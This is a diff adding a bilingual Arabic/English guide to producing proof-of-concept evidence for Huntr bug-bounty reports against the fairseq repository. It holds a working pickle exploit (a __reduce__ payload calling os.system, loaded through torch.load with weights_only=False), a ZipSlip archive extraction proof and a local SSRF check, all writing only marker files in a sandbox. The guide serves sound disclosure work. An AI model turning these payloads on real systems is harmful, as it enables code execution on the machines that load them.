@@ -1,0 +1,186 @@
+{\rtf1\ansi\deff0
+{\fonttbl{\f0 Arial;}{\f1 Courier New;}}
+{\colortbl;\red0\green0\blue0;}
+\fs24
+\pard\b Huntr Practical Proof Guide (AR/EN)\b0\par
+\pard\fs20 Generated for: ZeroCyber-HF-Space\par
+\pard\fs20 Reference: Huntr Guidelines \i https://huntr.com/guidelines\i0\par
+\pard\fs20 \par
+\pard\b 0) Safety & Scope (IMPORTANT)\b0\par
+\pard\fs20 \par
+\pard\b Arabic (العربية)\b0\par
+\pard\fs20 - نفّذ الاختبارات داخل بيئة معزولة (VM/Windows Sandbox/WSL) لتجنب أي ضرر.\par
+\pard\fs20 - لا تستخدم PoC ضد أنظمة حقيقية أو خارجية. الهدف إثبات محلي قابل للتوثيق.\par
+\pard\fs20 - Huntr يركز على \b الأثر الخارجي\b0 : تحكم مهاجم + وصول للمسار + تأثير (RCE/Write/SSRF) + PoC قابل لإعادة الإنتاج.\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 - Run everything in an isolated environment (VM / Windows Sandbox / WSL).\par
+\pard\fs20 - Do NOT target live systems. This is for local, reproducible proof only.\par
+\pard\fs20 - Huntr focuses on \b real external impact\b0 : attacker control + reachable path + impact + reproducible PoC.\par
+\pard\fs20 \par
+\pard\b 1) Quick Checklist (what screenshots to collect)\b0\par
+\pard\fs20 \par
+\pard\b Arabic\b0\par
+\pard\fs20 التزم بهذه 6 أدلة/صور لكل تقرير:\par
+\pard\fs20 1) \b Vulnerable code\b0 : سطر الكود (أو excerpt) مع رقم السطر.\par
+\pard\fs20 2) \b Attacker control\b0 : أين يتحكم المهاجم (URL / ملف / باراميتر).\par
+\pard\fs20 3) \b Reachability\b0 : كيف يصل التنفيذ لهذا السطر (وظيفة/CLI/endpoint/تحميل).\par
+\pard\fs20 4) \b PoC artifact\b0 : ملف/سكريبت PoC.\par
+\pard\fs20 5) \b Impact\b0 : دليل التأثير (marker file / network trace / file write خارج المسار).\par
+\pard\fs20 6) \b Expected vs Actual\b0 : جملة قصيرة (المفروض لا يحدث / لكنه حدث).\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 Collect these 6 evidences per report:\par
+\pard\fs20 1) Vulnerable code (line-numbered).\par
+\pard\fs20 2) Attacker-controlled input.\par
+\pard\fs20 3) Reachability path.\par
+\pard\fs20 4) PoC artifact.\par
+\pard\fs20 5) Impact proof.\par
+\pard\fs20 6) Expected vs Actual.\par
+\pard\fs20 \par
+\pard\b 2) Running your scanner (to generate drafts + PoC templates)\b0\par
+\pard\fs20 \par
+\pard\b Arabic\b0\par
+\pard\fs20 داخل المشروع \b F:\ZeroCyber_Lab\ZeroCyber-HF-Space\b0 شغّل:\par
+\pard\fs20 \par
+\pard{\f1\fs18 python app.py --url "https://github.com/facebookresearch/fairseq" --max-files 300 --output "report_fairseq.html" --format html --huntr-drafts "huntr_fairseq.md" --poc-dir "poc_fairseq"}\par
+\pard\fs20 \par
+\pard\fs20 \b النتائج المتوقعة\b0 :\par
+\pard\fs20 - تقرير HTML: report_fairseq.html\par
+\pard\fs20 - مسودات Huntr: huntr_fairseq.md\par
+\pard\fs20 - قوالب PoC: مجلد poc_fairseq\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 Run inside \b F:\ZeroCyber_Lab\ZeroCyber-HF-Space\b0 :\par
+\pard\fs20 \par
+\pard{\f1\fs18 python app.py --url "https://github.com/facebookresearch/fairseq" --max-files 300 --output "report_fairseq.html" --format html --huntr-drafts "huntr_fairseq.md" --poc-dir "poc_fairseq"}\par
+\pard\fs20 \par
+\pard\fs20 Expected outputs:\par
+\pard\fs20 - HTML report\par
+\pard\fs20 - Huntr markdown drafts\par
+\pard\fs20 - PoC templates directory\par
+\pard\fs20 \par
+\pard\b 3) Practical Proof: torch.load(weights_only=False) (RCE on load)\b0\par
+\pard\fs20 \par
+\pard\b Goal\b0\par
+\pard\fs20 Prove a malicious checkpoint triggers code execution at load time (marker file created).\par
+\pard\fs20 \par
+\pard\b Arabic Steps (خطوات عربية)\b0\par
+\pard\fs20 \par
+\pard\fs20 \b A) استنساخ المستودع وتجهيز بيئة\b0\par
+\pard{\f1\fs18 cd F:\ZeroCyber_Lab\par
+git clone https://github.com/facebookresearch/fairseq\par
+cd fairseq\par
+python -m venv .venv\par
+.\.venv\Scripts\activate\par
+pip install -U pip\par
+pip install -e .}\par
+\pard\fs20 \par
+\pard\fs20 \b Expected\b0 : التثبيت يكتمل بدون أخطاء.\par
+\pard\fs20 \par
+\pard\fs20 \b B) إنشاء checkpoint خبيث (Marker)\b0\par
+\pard\fs20 أنشئ ملف \b make_malicious_ckpt.py\b0 في مجلد fairseq:\par
+\pard{\f1\fs18 # make_malicious_ckpt.py\par
+import os\par
+import torch\par
+\par
+class Exploit:\par
+    def __reduce__(self):\par
+        return (os.system, ("cmd /c echo POC_TORCH_LOAD_TRIGGERED > poc_torch_marker.txt",))\par
+\par
+payload = {"evil": Exploit()}\par
+torch.save(payload, "malicious.pt")\par
+print("Created malicious.pt")\par
+}\par
+\pard\fs20 \par
+\pard\fs20 ثم شغّله:\par
+\pard{\f1\fs18 python .\make_malicious_ckpt.py}\par
+\pard\fs20 \par
+\pard\fs20 \b Expected\b0 : يتولد ملف malicious.pt\par
+\pard\fs20 \par
+\pard\fs20 \b C) Trigger التحميل (إثبات التنفيذ)\b0\par
+\pard\fs20 أنشئ ملف \b trigger_load.py\b0 :\par
+\pard{\f1\fs18 # trigger_load.py\par
+import torch\par
+torch.load("malicious.pt", map_location="cpu", weights_only=False)\par
+print("load done")\par
+}\par
+\pard\fs20 شغّل:\par
+\pard{\f1\fs18 python .\trigger_load.py}\par
+\pard\fs20 \par
+\pard\fs20 \b Expected Impact\b0 : يتولد ملف \b poc_torch_marker.txt\b0\par
+\pard\fs20 تحقق وصوّر:\par
+\pard{\f1\fs18 dir poc_torch_marker.txt\par
+type poc_torch_marker.txt}\par
+\pard\fs20 \par
+\pard\fs20 \b D) لقطات شاشة احترافية\b0\par
+\pard\fs20 - لقطة لتشغيل trigger_load.py\par
+\pard\fs20 - لقطة لعرض محتوى poc_torch_marker.txt\par
+\pard\fs20 - لقطة من excerpt داخل huntr_fairseq.md يوضح السطر vulnerable في fairseq\par
+\pard\fs20 \par
+\pard\b English Steps\b0\par
+\pard\fs20 Follow the same steps above; key expected impact is creation of \b poc_torch_marker.txt\b0 after running trigger_load.py.\par
+\pard\fs20 \par
+\pard\b 4) Practical Proof: ZipSlip/TarSlip (extractall)\b0\par
+\pard\fs20 \par
+\pard\b Goal\b0\par
+\pard\fs20 Prove archive extraction writes a file outside the intended directory.\par
+\pard\fs20 \par
+\pard\b Arabic\b0\par
+\pard\fs20 \b A) توليد أرشيف خبيث\b0\par
+\pard\fs20 شغّل القالب الذي يولده مشروعك (مثلاً):\par
+\pard{\f1\fs18 python .\poc_fairseq\poc_zip_tar_slip.py}\par
+\pard\fs20 \par
+\pard\fs20 \b Expected\b0 : zipslip.zip و tarslip.tar\par
+\pard\fs20 \par
+\pard\fs20 \b B) إثبات الأثر\b0\par
+\pard\fs20 أنشئ مجلد استخراج:\par
+\pard{\f1\fs18 mkdir extract_test\par
+cd extract_test}\par
+\pard\fs20 ثم أنشئ extract_zip.py:\par
+\pard{\f1\fs18 import zipfile\par
+with zipfile.ZipFile("..\\\\zipslip.zip") as z:\par
+    z.extractall(".")\par
+print("done")\par
+}\par
+\pard\fs20 شغّل:\par
+\pard{\f1\fs18 python .\extract_zip.py}\par
+\pard\fs20 \par
+\pard\fs20 \b Expected Impact\b0 : ظهور ملف خارج المسار (حسب الصلاحيات)، مثل:\par
+\pard{\f1\fs18 dir ..\poc_zip_slip.txt\par
+type ..\poc_zip_slip.txt}\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 Expected outcome is a file written outside extraction directory (if vulnerable path exists and OS permissions allow it). Capture directory listing + file content.\par
+\pard\fs20 \par
+\pard\b 5) Practical Proof: SSRF (network access)\b0\par
+\pard\fs20 \par
+\pard\b Goal\b0\par
+\pard\fs20 Show the code fetches an attacker-controlled URL and can reach internal endpoints.\par
+\pard\fs20 \par
+\pard\b Arabic\b0\par
+\pard\fs20 أفضل إثبات محلي احترافي:\par
+\pard\fs20 1) شغّل سيرفر محلي:\par
+\pard{\f1\fs18 python -m http.server 8888}\par
+\pard\fs20 2) مرّر URL للمسار الضعيف: http://127.0.0.1:8888/\par
+\pard\fs20 3) \b Expected Impact\b0 : تظهر طلبات GET في نافذة السيرفر + لقطات شاشة.\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 Run a local HTTP server, then feed the vulnerable path a URL like http://127.0.0.1:8888/ and capture the request in server logs.\par
+\pard\fs20 \par
+\pard\b 6) What to write in Huntr report (short template)\b0\par
+\pard\fs20 \par
+\pard\b Arabic\b0\par
+\pard\fs20 - \b Summary\b0 : ما الثغرة؟ أين؟\par
+\pard\fs20 - \b Impact\b0 : ماذا يستطيع المهاجم أن يفعل؟\par
+\pard\fs20 - \b Attacker control + Reachability\b0 : كيف يصل؟ ما المدخل؟\par
+\pard\fs20 - \b PoC\b0 : خطوات تشغيل + نتائج متوقعة + صور.\par
+\pard\fs20 \par
+\pard\b English\b0\par
+\pard\fs20 - Summary: what/where\par
+\pard\fs20 - Impact: what attacker gets\par
+\pard\fs20 - Attacker control + reachability\par
+\pard\fs20 - PoC: steps + expected outputs + screenshots\par
+\pard\fs20 \par
+\pard\b End\b0\par
+}
